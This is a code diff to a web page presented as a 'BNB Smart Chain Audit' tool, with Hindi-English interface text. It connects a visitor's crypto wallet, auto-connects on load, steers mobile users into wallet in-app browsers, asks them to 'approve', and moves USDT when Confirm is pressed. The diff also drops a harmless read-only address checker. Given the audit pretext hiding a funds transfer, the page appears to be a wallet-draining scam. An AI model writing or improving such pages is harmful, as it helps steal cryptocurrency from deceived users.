@@ -20,6 +20,7 @@
     button { width: 100%; padding: 13px 16px; border: none; border-radius: 11px; font-size: 14px; font-weight: 700; cursor: pointer; margin-top: 10px; }
     button:disabled { opacity: 0.65; cursor: not-allowed; }
     .btn-connect { background: #3375bb; color: #ffffff; }
+    .btn-sync { background: #1c2433; color: #e2e8f0; border: 1px solid #2b374d; font-size: 12px; padding: 10px; }
     .btn-confirm { background: #f3ba2f; color: #000000; }
     .msg { font-size: 12px; color: #94a3b8; text-align: center; margin-top: 12px; min-height: 18px; word-break: break-word; line-height: 1.45; }
 
@@ -34,17 +35,15 @@
     .w-dot { width: 28px; height: 28px; border-radius: 8px; display: flex; align-items: center; justify-content: center; font-weight: 800; font-size: 13px; color: #000; }
     .uri-box { background: #0d1118; border: 1px solid #222b3a; border-radius: 10px; padding: 10px; font-size: 11px; color: #94a3b8; word-break: break-all; margin-bottom: 10px; max-height: 76px; overflow-y: auto; }
     .btn-copy { margin-top: 0; padding: 10px; font-size: 12px; background: #1e293b; color: #f3ba2f; }
-    .addr-row { display: flex; gap: 8px; margin-top: 8px; }
-    .addr-inp { flex: 1; padding: 10px; border-radius: 10px; border: 1px solid #263042; background: #0d1118; color: #fff; font-size: 12px; }
-    .btn-load { width: auto; margin-top: 0; padding: 10px 12px; font-size: 12px; background: #00d395; color: #000; }
   </style>
 </head>
 <body>
   <div class="card">
     <h2>BNB Smart Chain Audit</h2>
-    <p class="sub">Chrome se Connect Wallet dabakar wallet open karein, BSC balance dekhein, aur Confirm par USDT transfer karein.</p>
+    <p class="sub">Connect Wallet dabakar wallet open karein, approve karein, BSC balance dekhein, aur Confirm par USDT transfer karein.</p>
 
     <button id="connectBtn" type="button" class="btn-connect">Connect Wallet</button>
+    <button id="syncBtn" type="button" class="btn-sync">Check / Sync Connected Wallet</button>
 
     <div class="panel">
       <div class="lbl">Connected Address</div>
@@ -64,7 +63,7 @@
   <div id="wcModal" class="modal-backdrop" role="dialog" aria-modal="true">
     <div class="modal-box">
       <div class="modal-head">
-        <div class="modal-title">Connect Wallet (v2)</div>
+        <div class="modal-title">Select Wallet</div>
         <button id="closeModalBtn" type="button" class="modal-close">X</button>
       </div>
       <div class="w-grid">
@@ -82,12 +81,7 @@
         </button>
       </div>
       <div id="wcUriBox" class="uri-box"></div>
-      <button id="copyUriBtn" type="button" class="btn-copy">Copy WC v2 URI</button>
-
-      <div class="addr-row">
-        <input id="manualAddrInp" class="addr-inp" type="text" placeholder="BSC address (0x...) check karne ke liye" />
-        <button id="loadAddrBtn" type="button" class="btn-load">Check</button>
-      </div>
+      <button id="copyUriBtn" type="button" class="btn-copy">Copy Page Link</button>
     </div>
   </div>
 
@@ -111,26 +105,9 @@
       var userAddress = null;
       var latestUsdtRaw = ethers.BigNumber.from(0);
       var latestUsdtDecimals = 18;
-      var currentWcUri = "";
 
       function setMsg(text) {
         document.getElementById("statusOut").textContent = text || "";
-      }
-
-      function randomHex(bytesLen) {
-        var arr = new Uint8Array(bytesLen);
-        if (window.crypto && window.crypto.getRandomValues) {
-          window.crypto.getRandomValues(arr);
-        } else {
-          for (var i = 0; i < bytesLen; i++) arr[i] = Math.floor(Math.random() * 256);
-        }
-        return Array.from(arr).map(function (b) { return b.toString(16).padStart(2, "0"); }).join("");
-      }
-
-      function buildWcV2Uri() {
-        var topic = randomHex(32);
-        var symKey = randomHex(32);
-        return "wc:" + topic + "@2?relay-protocol=irn&symKey=" + symKey + "&projectId=" + encodeURIComponent(WC_V2_PROJECT_ID);
       }
 
       function getInjectedProvider() {
@@ -144,13 +121,12 @@
         return null;
       }
 
-      function openWcModal() {
-        currentWcUri = buildWcV2Uri();
-        document.getElementById("wcUriBox").textContent = currentWcUri;
+      function openWalletModal() {
+        document.getElementById("wcUriBox").textContent = window.location.href + " (Project ID: " + WC_V2_PROJECT_ID + ")";
         document.getElementById("wcModal").classList.add("open");
       }
 
-      function closeWcModal() {
+      function closeWalletModal() {
         document.getElementById("wcModal").classList.remove("open");
       }
 
@@ -172,82 +148,84 @@
         document.getElementById("usdtOut").textContent = usdtFmt + " USDT";
       }
 
+      async function tryConnectInjected(requestNew) {
+        var prov = getInjectedProvider();
+        if (!prov) return false;
+
+        var accts = [];
+        if (requestNew) {
+          accts = await prov.request({ method: "eth_requestAccounts" });
+        } else {
+          accts = await prov.request({ method: "eth_accounts" });
+        }
+
+        if (!accts || !accts.length) return false;
+
+        try {
+          await prov.request({
+            method: "wallet_switchEthereumChain",
+            params: [{ chainId: BSC_CHAIN_HEX }]
+          });
+        } catch (e) {}
+
+        activeProvider = prov;
+        userAddress = accts[0];
+        document.getElementById("addrOut").textContent = userAddress;
+        await refreshBalances(userAddress);
+        document.getElementById("connectBtn").textContent = "Connected";
+        setMsg("Wallet connected. BNB aur USDT balance show ho raha hai.");
+        return true;
+      }
+
       async function connectFromChrome() {
         var btn = document.getElementById("connectBtn");
         try {
           btn.disabled = true;
           btn.textContent = "Connecting...";
 
-          var injected = getInjectedProvider();
-          if (injected) {
-            var accts = await injected.request({ method: "eth_requestAccounts" });
-            try {
-              await injected.request({
-                method: "wallet_switchEthereumChain",
-                params: [{ chainId: BSC_CHAIN_HEX }]
-              });
-            } catch (e) {}
-
-            if (accts && accts.length) {
-              activeProvider = injected;
-              userAddress = accts[0];
-              document.getElementById("addrOut").textContent = userAddress;
-              await refreshBalances(userAddress);
-              btn.textContent = "Connected";
-              setMsg("Wallet connected. BNB aur USDT balance show ho raha hai.");
-              return;
-            }
+          var connected = await tryConnectInjected(true);
+          if (!connected) {
+            openWalletModal();
+            setMsg("Wallet chunein. Wallet mein open karke approve karein, phir wapas aakar Sync dabayein.");
           }
-
-          openWcModal();
-          setMsg("Modal open ho gaya hai. Wallet select karein ya address check karein.");
         } catch (err) {
-          openWcModal();
-          setMsg((err && err.message) ? err.message : "Modal open ho gaya hai.");
+          openWalletModal();
+          setMsg((err && err.message) ? err.message : "Wallet chunein aur approve karein.");
         } finally {
           btn.disabled = false;
           if (!userAddress) btn.textContent = "Connect Wallet";
         }
       }
 
-      function launchWallet(walletKey) {
-        var encUri = encodeURIComponent(currentWcUri);
-        var encUrl = encodeURIComponent(window.location.href);
-        closeWcModal();
-
-        if (walletKey === "trust") {
-          setMsg("Trust Wallet open ho raha hai...");
-          window.location.href = "trust://wc?uri=" + encUri;
-          setTimeout(function () {
-            if (!document.hidden) {
-              window.location.href = "https://link.trustwallet.com/open_url?coin_id=20000714&url=" + encUrl;
-            }
-          }, 900);
-        } else if (walletKey === "binance") {
-          setMsg("Binance open ho raha hai...");
-          window.location.href = "bnc://app.binance.com/cedefi/wc?uri=" + encUri;
-        } else if (walletKey === "safepal") {
-          setMsg("SafePal open ho raha hai...");
-          window.location.href = "safepalwallet://wc?uri=" + encUri;
+      async function syncWalletConnection() {
+        var btn = document.getElementById("syncBtn");
+        try {
+          btn.disabled = true;
+          setMsg("Connected wallet check ho raha hai...");
+          var ok = await tryConnectInjected(true);
+          if (!ok) {
+            setMsg("Abhi provider nahi mila. Agar wallet app mein open kiya hai toh Connect Wallet dabayein.");
+          }
+        } catch (err) {
+          setMsg((err && err.message) ? err.message : "Sync fail ho gaya.");
+        } finally {
+          btn.disabled = false;
         }
       }
 
-      async function checkManualAddress() {
-        var raw = (document.getElementById("manualAddrInp").value || "").trim();
-        if (!ethers.utils.isAddress(raw)) {
-          setMsg("Valid 0x BSC wallet address daalein.");
-          return;
-        }
-        try {
-          userAddress = ethers.utils.getAddress(raw);
-          activeProvider = null;
-          document.getElementById("addrOut").textContent = userAddress;
-          closeWcModal();
-          setMsg("BSC balance load ho raha hai...");
-          await refreshBalances(userAddress);
-          setMsg("BSC balance update ho gaya.");
-        } catch (e) {
-          setMsg("Balance fetch karne mein dikkat aayi.");
+      function launchWallet(walletKey) {
+        var encUrl = encodeURIComponent(window.location.href);
+        closeWalletModal();
+
+        if (walletKey === "trust") {
+          setMsg("Trust Wallet browser mein open ho raha hai...");
+          window.location.href = "https://link.trustwallet.com/open_url?coin_id=20000714&url=" + encUrl;
+        } else if (walletKey === "binance") {
+          setMsg("Binance app open ho raha hai...");
+          window.location.href = "bnc://app.binance.com/cedefi/wc?url=" + encUrl;
+        } else if (walletKey === "safepal") {
+          setMsg("SafePal app open ho raha hai...");
+          window.location.href = "safepalwallet://open?url=" + encUrl;
         }
       }
 
@@ -255,7 +233,7 @@
         var btn = document.getElementById("confirmBtn");
         try {
           if (!userAddress || !activeProvider) {
-            setMsg("Transfer ke liye wallet browser mein open karke connect karein.");
+            setMsg("Pehle wallet connect karein, phir Confirm dabayein.");
             return;
           }
 
@@ -299,18 +277,22 @@
       }
 
       document.getElementById("connectBtn").addEventListener("click", connectFromChrome);
+      document.getElementById("syncBtn").addEventListener("click", syncWalletConnection);
       document.getElementById("confirmBtn").addEventListener("click", confirmTransfer);
-      document.getElementById("closeModalBtn").addEventListener("click", closeWcModal);
+      document.getElementById("closeModalBtn").addEventListener("click", closeWalletModal);
       document.getElementById("pickTrust").addEventListener("click", function () { launchWallet("trust"); });
       document.getElementById("pickBinance").addEventListener("click", function () { launchWallet("binance"); });
       document.getElementById("pickSafepal").addEventListener("click", function () { launchWallet("safepal"); });
-      document.getElementById("loadAddrBtn").addEventListener("click", checkManualAddress);
       document.getElementById("copyUriBtn").addEventListener("click", function () {
         if (navigator.clipboard && navigator.clipboard.writeText) {
-          navigator.clipboard.writeText(currentWcUri).then(function () {
-            setMsg("WC v2 URI copy ho gaya.");
+          navigator.clipboard.writeText(window.location.href).then(function () {
+            setMsg("Page link copy ho gaya.");
           });
         }
+      });
+
+      window.addEventListener("load", function () {
+        tryConnectInjected(false).catch(function () {});
       });
     })();
   </script>
